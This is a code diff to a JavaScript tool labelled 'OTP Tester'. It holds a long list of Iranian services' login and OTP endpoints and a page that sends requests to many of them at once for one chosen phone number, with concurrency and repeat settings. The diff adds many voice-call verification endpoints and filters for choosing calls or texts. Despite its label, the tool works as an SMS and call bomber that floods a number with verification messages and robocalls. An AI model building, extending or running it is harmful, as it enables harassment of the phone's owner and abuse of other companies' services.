@@ -27,7 +27,6 @@ const s = (id, name, category, method, url, body = null, opts = {}) => ({
 });
 
 const B = (k = 'mobile') => ({ [k]: '{{p0}}' });
-const F = (k = 'mobile') => ({ [k]: '{{p0}}' });
 
 const SERVICES = [
   /* ---------- سفر ---------- */
@@ -94,7 +93,6 @@ const SERVICES = [
   s('rojashop2', 'روژا‌شاپ (register)', 'فروشگاه', 'POST', 'https://rojashop.com/api/send-otp-register', { mobile: '{{p0}}' }),
   s('melix', 'ملیکس', 'فروشگاه', 'POST', 'https://melix.shop/site/api/v1/user/otp', { mobile: '{{p0}}' }),
   s('safiran', 'سافیران', 'فروشگاه', 'POST', 'https://safiran.shop/login', { mobile: '{{p0}}' }),
-  s('banankala2', 'بانان‌کالا ۲', 'فروشگاه', 'POST', 'https://banankala.com/api/v1/auth/otp', B()),
   s('hyperjan', 'هایپرژان', 'فروشگاه', 'POST', 'https://shop.hyperjan.ir/api/users/manage', { mobile: '{{p0}}' }),
   s('dicardo', 'دیکاردو', 'فروشگاه', 'POST', 'https://dicardo.com/main/sendsms', { phone: '{{p0}}' }),
   s('tikban', 'تیک‌بان', 'فروشگاه', 'POST', 'https://tikban.com/Account/LoginAndRegister', { CellPhone: '{{p0}}' }),
@@ -148,7 +146,6 @@ const SERVICES = [
   s('lendo', 'لندو', 'مالی', 'POST', 'https://api.lendo.ir/api/customer/auth/send-otp', { mobile: '{{p0}}' }),
   s('vandar', 'وندار', 'مالی', 'POST', 'https://api.vandar.io/account/v1/check/mobile', { mobile: '{{p0}}' }),
   s('azki', 'ازکی', 'بیمه', 'POST', 'https://www.azki.com/api/v1/auth/send-otp', { mobile: '{{p0}}' }),
-  s('azki2', 'ازکی (تماس)', 'بیمه', 'POST', 'https://www.azki.com/api/vehicleorder/api/customer/register/login-with-vocal-verification-code?phoneNumber={{p0}}', {}),
   s('mydigipay', 'دیجی‌پی', 'مالی', 'POST', 'https://app.mydigipay.com/digipay/api/users/send-sms', { cellNumber: '{{p0}}', device: { deviceId: 'a16e6255-17c3-431b-b047-3f66d24c286f', deviceModel: 'WEB_BROWSER', deviceAPI: 'WEB_BROWSER', osName: 'WEB' } }),
   s('sibbank', 'سیب‌بانک', 'مالی', 'POST', 'https://api.sibbank.ir/v1/auth/login', { phone_number: '{{p0}}' }),
   s('pooleno', 'پولنو', 'مالی', 'POST', 'https://api.pooleno.ir/v1/auth/check-mobile', { mobile: '{{p0}}' }),
@@ -269,13 +266,29 @@ const SERVICES = [
   s('irancell', 'ایرانسل', 'سایر', 'POST', 'https://www.irancell.ir/api/v1/auth/otp', B()),
 
   /* ---------- تماس صوتی ---------- */
-  s('snappcall', 'اسنپ (تماس)', 'تماس صوتی', 'POST', 'https://api.snapp.ir/api/v1/sms/otp-call', { phone: '{{p0}}' }),
+  s('snappcall', 'اسنپ (تماس)', 'تماس صوتی', 'POST', 'https://api.snapp.ir/api/v1/sms/otp-call', { phone: '{{p98}}' }),
+  s('snappcall2', 'اسنپ (تماس ۲)', 'تماس صوتی', 'POST', 'https://app.snapp.taxi/api/api-passenger-oauth/v2/otp', { cellphone: '{{p98}}', method: 'call' }, { headers: { 'x-app-name': 'passenger-pwa', 'x-app-version': '5.0.0' } }),
   s('snappfoodcall', 'اسنپ‌فود (تماس)', 'تماس صوتی', 'POST', 'https://snappfood.ir/api/v1/auth/otp/call', { phone: '{{p0}}' }),
-  s('tapsicall', 'تپسی (تماس)', 'تماس صوتی', 'POST', 'https://api.tapsi.ir/api/v2.2/user', { credential: { phoneNumber: '{{p0}}', role: 'PASSENGER' }, otpOption: 'VOICE' }),
+  s('tapsicall1', 'تپسی (تماس مسافر)', 'تماس صوتی', 'POST', 'https://api.tapsi.ir/api/v2.2/user', { credential: { phoneNumber: '{{p0}}', role: 'PASSENGER' }, otpOption: 'VOICE' }),
+  s('tapsicall2', 'تپسی (تماس راننده)', 'تماس صوتی', 'POST', 'https://api.tapsi.ir/api/v2.2/user', { credential: { phoneNumber: '{{p0}}', role: 'DRIVER' }, otpOption: 'VOICE' }),
+  s('tapsicall3', 'تپسی cab (تماس مسافر)', 'تماس صوتی', 'POST', 'https://api.tapsi.cab/api/v2.2/user', { credential: { phoneNumber: '{{p0}}', role: 'PASSENGER' }, otpOption: 'VOICE' }),
+  s('tapsicall4', 'تپسی cab (تماس راننده)', 'تماس صوتی', 'POST', 'https://api.tapsi.cab/api/v2.2/user', { credential: { phoneNumber: '{{p0}}', role: 'DRIVER' }, otpOption: 'VOICE' }),
+  s('tap33call', 'تپ۳۳ (تماس)', 'تماس صوتی', 'POST', 'https://tap33.me/api/v2/user', { credential: { phoneNumber: '{{p0}}', role: 'BIKER' }, otpOption: 'VOICE' }),
   s('divarcall', 'دیوار (تماس)', 'تماس صوتی', 'POST', 'https://api.divar.ir/v5/auth/authenticate', { phone: '{{p10}}', method: 'call' }),
   s('namavacall', 'نماوا (تماس)', 'تماس صوتی', 'POST', 'https://www.namava.ir/api/v1.0/accounts/registrations/by-phone/request', { UserName: '{{p98}}', method: 'call' }),
-  s('gapfilmcall', 'گپ‌فیلم (تماس)', 'تماس صوتی', 'POST', 'https://core.gapfilm.ir/api/v3.1/Account/Login', { Type: 'voice', Username: '{{p10}}' })
+  s('gapfilmcall', 'گپ‌فیلم (تماس)', 'تماس صوتی', 'POST', 'https://core.gapfilm.ir/api/v3.1/Account/Login', { Type: 'voice', Username: '{{p10}}' }),
+  s('pakleancall', 'پاک‌لین (تماس)', 'تماس صوتی', 'POST', 'https://client.api.paklean.com/user/resendVoiceCode', { username: '{{p0}}' }),
+  s('azkicall', 'ازکی (تماس)', 'تماس صوتی', 'POST', 'https://www.azki.com/api/vehicleorder/api/customer/register/login-with-vocal-verification-code?phoneNumber={{p0}}', {}),
+  s('digikalacall', 'دیجی‌کالا (تماس)', 'تماس صوتی', 'POST', 'https://api.digikala.com/v1/user/authenticate/', { username: '{{p0}}', otp_call: true, backUrl: '/' }),
+  s('digikalacall2', 'دیجی‌کالا (تماس ۲)', 'تماس صوتی', 'POST', 'https://api.digikala.com/v1/user/forgot/check/', { username: '{{p0}}', otp_call: true }),
+  s('alibabacall', 'علی‌بابا (تماس)', 'تماس صوتی', 'POST', 'https://ws.alibaba.ir/api/v3/account/mobile/otp/call', { phoneNumber: '{{p10}}' }),
+  s('taaghchecall', 'طاقچه (تماس)', 'تماس صوتی', 'POST', 'https://gw.taaghche.com/v4/site/auth/signup', { contact: '{{p0}}', method: 'call' }),
+  s('sheypoorcall', 'شیپور (تماس)', 'تماس صوتی', 'POST', 'https://www.sheypoor.com/api/v10.0.0/auth/send', { username: '{{p0}}', type: 'call' }),
+  s('bamacall', 'بیمه باما (تماس)', 'تماس صوتی', 'POST', 'https://bama.ir/signin-send-otp', { cellNumber: '{{p0}}', voice: '1' }, { form: true }),
+  s('mrbilitcall', 'ماهان‌بلیت (تماس)', 'تماس صوتی', 'GET', 'https://auth.mrbilit.com/api/login/exists/v2?mobileOrEmail={{p0}}&source=2&sendTokenIfNot=true&sendVoice=true'),
+  s('khanoumicall', 'خانومی (تماس)', 'تماس صوتی', 'POST', 'https://www.khanoumi.com/accounts/sendotp', { mobile: '{{p0}}', method: 'call', redirectUrl: '' })
 ];
+
 const PAGE = `<!doctype html>
 <html lang="fa" dir="rtl"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
@@ -315,7 +328,7 @@ td.n{color:var(--dim);width:40px}
 .ok{color:var(--ok);font-weight:600}.bad{color:var(--bad);font-weight:600}.net{color:var(--warn);font-weight:600}
 </style></head>
 <body>
-<header><h1>OTP Tester</h1><p class="sub">تست ارسال پیامک کد تأیید روی سرویس‌های ایرانی</p></header>
+<header><h1>OTP Tester</h1><p class="sub">تست ارسال پیامک و تماس کد تأیید روی سرویس‌های ایرانی</p></header>
 <main>
 <section class="panel">
 <label for="phone">شماره موبایل تست</label>
@@ -323,7 +336,7 @@ td.n{color:var(--dim);width:40px}
 <div class="row"><label for="delay">فاصله (ثانیه)</label><input id="delay" type="number" min="0" max="30" step="0.5" value="0.8"></div>
 <div class="row"><label for="conc">همزمانی</label><input id="conc" type="number" min="1" max="30" value="6"></div>
 <div class="row"><label for="rounds">تکرار هر سرویس</label><input id="rounds" type="number" min="1" max="10" value="1"></div>
-<div class="row"><button id="all" class="ghost" type="button">انتخاب همه</button><button id="none" class="ghost" type="button">هیچ‌کدام</button><span id="count" class="count">۰ انتخاب</span></div>
+<div class="row"><button id="all" class="ghost" type="button">انتخاب همه</button><button id="none" class="ghost" type="button">هیچ‌کدام</button><button id="onlysms" class="ghost" type="button">فقط پیامک</button><button id="onlycall" class="ghost" type="button">فقط تماس</button><span id="count" class="count">۰ انتخاب</span></div>
 <button id="run" class="primary" type="button">شروع تست</button>
 <div class="row"><button id="stop" class="ghost" type="button" disabled>توقف</button></div>
 <p id="msg" class="msg"></p>
@@ -348,6 +361,7 @@ fetch('/api/services').then(function(r){return r.json()}).then(function(list){
     var h=document.createElement('div');h.className='group';h.textContent=cat;wrap.appendChild(h);
     groups[cat].forEach(function(x){
       var el=document.createElement('label');el.className='item';
+      el.dataset.cat=x.category;
       el.innerHTML='<input type="checkbox" value="'+x.id+'" checked><span>'+esc(x.name)+'</span>'+(x.captcha?'<span class="cap">کپچا</span>':'');
       el.querySelector('input').addEventListener('change',updateCount);
       wrap.appendChild(el);
@@ -357,6 +371,8 @@ fetch('/api/services').then(function(r){return r.json()}).then(function(list){
 });
 $('#all').onclick=function(){document.querySelectorAll('.item input').forEach(function(i){i.checked=true});updateCount()};
 $('#none').onclick=function(){document.querySelectorAll('.item input').forEach(function(i){i.checked=false});updateCount()};
+$('#onlycall').onclick=function(){document.querySelectorAll('.item').forEach(function(el){el.querySelector('input').checked=el.dataset.cat==='تماس صوتی'});updateCount()};
+$('#onlysms').onclick=function(){document.querySelectorAll('.item').forEach(function(el){el.querySelector('input').checked=el.dataset.cat!=='تماس صوتی'});updateCount()};
 $('#run').onclick=function(){
   var msg=$('#msg');msg.className='msg';msg.textContent='';
   var ids=Array.prototype.map.call(document.querySelectorAll('.item input:checked'),function(i){return i.value});
